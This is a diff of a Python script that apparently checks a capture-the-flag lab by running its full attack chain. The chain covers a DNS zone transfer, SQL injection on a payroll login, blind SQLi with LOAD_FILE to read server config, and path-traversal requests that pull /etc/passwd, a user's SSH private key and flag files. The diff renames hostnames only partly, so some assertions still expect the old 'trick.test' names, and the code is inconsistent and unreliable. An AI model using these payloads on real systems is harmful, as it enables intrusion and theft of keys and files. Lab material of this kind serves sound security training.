@@ -43,7 +43,7 @@ def http(host, path="/", data=None):
 
 def login_probe(username):
     return http(
-        "preprod-payroll.trick.test",
+        "pay.trick.ttp",
         "/ajax.php?action=login",
         {"username": username, "password": "not-the-password"},
     ).strip()
@@ -90,14 +90,14 @@ def main():
     target_ip = TARGET_IP
     reverse = run(["dig", "-x", target_ip, "@" + target_ip, "+short"]).stdout.strip()
     assert reverse == "trick.test.", f"unexpected PTR: {reverse!r}"
-    axfr = run(["dig", "axfr", "trick.test", "@" + target_ip]).stdout
+    axfr = run(["dig", "axfr", "trick.ttp", "@" + target_ip]).stdout
     assert "preprod-payroll.trick.test." in axfr
     assert "preprod-marketing.trick.test." not in axfr
     print("PASS: real PTR response and transferable authoritative zone")
 
     print("== Virtual-host discovery ==")
     landing = http(target_ip, "/")
-    payroll = http("preprod-payroll.trick.test", "/")
+    payroll = http("pay.trick.ttp", "/")
     assert "Coming Soon" in landing
     assert "Payroll Management System" in payroll
     print(f"PASS: initial HTTP entry uses literal target IP:80 ({target_ip})")
@@ -109,7 +109,7 @@ def main():
     from urllib.request import HTTPCookieProcessor, build_opener
     browser = build_opener(HTTPCookieProcessor(CookieJar()))
     def payroll_page(path, form=None):
-        headers = {"Host": "preprod-payroll.trick.test"}
+        headers = {"Host": "pay.trick.ttp"}
         payload = None if form is None else urlencode(form).encode()
         if payload is not None:
             headers["Content-Type"] = "application/x-www-form-urlencoded"
@@ -137,14 +137,14 @@ def main():
     print("== Real SQL injection and database FILE boundary ==")
     assert login_probe("not-a-real-user") == "3"
     assert login_probe("' OR 1=1 -- -") == "1"
-    marker = "' OR IF(LOCATE('preprod-marketing.trick.test',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
+    marker = "' OR IF(LOCATE('mkt.trick.ttp',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(marker) == "1", "MariaDB FILE read did not expose the actual Nginx vhost config"
     # Recover the hidden vhost name through the same blind SQLi/FILE oracle;
     # do not hardcode it into the player path before the config has been read.
     marketing_host = extract_blind(
         "SUBSTRING_INDEX(SUBSTRING_INDEX(LOAD_FILE('/etc/nginx/http.d/trick.conf'),"
         "'server_name ',-1),';',1)",
-        "preprod-marketing.trick.test",
+        "mkt.trick.ttp",
     )
     marketing = http(marketing_host, "/")
     assert "Technology that moves your business forward" in marketing
@@ -184,28 +184,28 @@ def main():
 
     print("== Genuine PHP include traversal ==")
     passwd = http(
-        "preprod-marketing.trick.test",
+        "mkt.trick.ttp",
         "/index.php?" + urlencode({"page": "....//....//....//etc/passwd"}),
     )
     assert re.search(r"^michael:x:1001:", passwd, re.M), "nested traversal did not read the real /etc/passwd"
     status = http(
-        "preprod-marketing.trick.test",
+        "mkt.trick.ttp",
         "/index.php?" + urlencode({"page": "....//....//....//proc/self/status"}),
     )
     uid = re.search(r"^Uid:\s+(\d+)", status, re.M)
     assert uid and uid.group(1) == "1001", f"marketing PHP-FPM is not running as michael: {uid.group(0) if uid else 'Uid missing'}"
     private_key = http(
-        "preprod-marketing.trick.test",
+        "mkt.trick.ttp",
         "/index.php?" + urlencode({"page": "....//....//....//home/michael/.ssh/id_rsa"}),
     )
     assert "BEGIN OPENSSH PRIVATE KEY" in private_key
     user_flag_lfi = http(
-        "preprod-marketing.trick.test",
+        "mkt.trick.ttp",
         "/index.php?" + urlencode({"page": "....//....//....//home/michael/user.txt"}),
     )
     assert USER_FLAG in user_flag_lfi, "the Marketing LFI should expose the User Flag as the michael PHP-FPM pool"
     root_flag_lfi = http(
-        "preprod-marketing.trick.test",
+        "mkt.trick.ttp",
         "/index.php?" + urlencode({"page": "....//....//....//root/root.txt"}),
     )
     assert ROOT_FLAG not in root_flag_lfi, "the michael PHP-FPM pool must not read the Root Flag"
